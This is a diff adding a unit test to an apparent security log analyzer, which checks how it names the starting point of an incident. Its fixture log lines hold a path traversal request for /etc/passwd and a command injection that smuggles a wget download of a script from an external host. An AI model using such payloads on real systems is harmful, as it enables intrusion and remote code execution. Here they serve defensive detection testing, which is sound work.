@@ -585,6 +585,30 @@ class NoLinkTest(unittest.TestCase):
         self.assertIn("Not seen: commands, credentials in clear.", sit)
         self.assertNotIn("Commands:", sit)
 
+    def test_a_detection_spread_over_the_period_is_not_how_it_started(self):
+        # owner, shapes #1, 2026-12-10: "the initial entry makes no sense": Path traversal seen over the whole period
+        # (thousands of events across weeks) was told as the entry point that later steps linked back to
+        from voyager.analyzers import incident
+        H = 3600
+
+        def step(i, rule, title, t0, t1, hits):
+            return {"id": f"d{i}", "rule": rule, "title": title, "source": "web", "t0": t0 * H, "t1": t1 * H,
+                    "count": len(hits), "sev": "high", "criterion": "", "detail": "", "hits": hits}
+        res = {"period": [0, 600 * H - 1],
+               "hits": [{"t": 2 * H, "host": "web-01", "raw": "GET /../../etc/passwd HTTP/1.1"},
+                        {"t": 590 * H, "host": "web-01", "raw": "GET /../../etc/passwd HTTP/1.1"},
+                        {"t": 369 * H, "host": "web-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"},
+                        {"t": 370 * H, "host": "web-01", "raw": f"GET /x.sh HTTP/1.1 from {EXT}"}],
+               "findings": [step(0, "web.traversal", "Path traversal", 2, 590, [0, 1]),
+                            step(1, "web.cmd", "Command injection", 369, 369, [2]),
+                            step(2, "web.sqli", "SQL injection", 370, 370, [3])]}
+        model = incident.build(res, set())
+        start = dict(incident.summary(res, model))["How it started"]
+        self.assertIn("Command injection", start)
+        self.assertNotIn("Path traversal", start)
+        crit = dict(incident.scope(res, model))["Criterion: How it started"]
+        self.assertIn("at least half the period", crit)
+
     def test_changes_are_told_as_bursts_holding_the_steps(self):
         # owner, shapes #1, 2026-12-10: the activity centres on when new logs appeared and a window that stayed very
         # active; "16 sources started or spiked; they are not attack patterns" hid that steps 1-8 came from them
